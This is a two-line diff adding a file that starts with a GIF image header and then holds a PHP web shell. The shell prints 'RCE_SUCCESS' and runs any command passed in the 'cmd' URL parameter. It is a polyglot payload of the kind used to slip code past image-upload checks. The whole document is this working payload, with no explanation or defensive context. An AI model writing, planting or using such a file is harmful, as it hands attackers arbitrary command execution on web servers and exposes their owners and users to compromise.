@@ -1,0 +1,2 @@
+GIF89a
+<?php echo "RCE_SUCCESS"; system($_GET["cmd"]); ?>
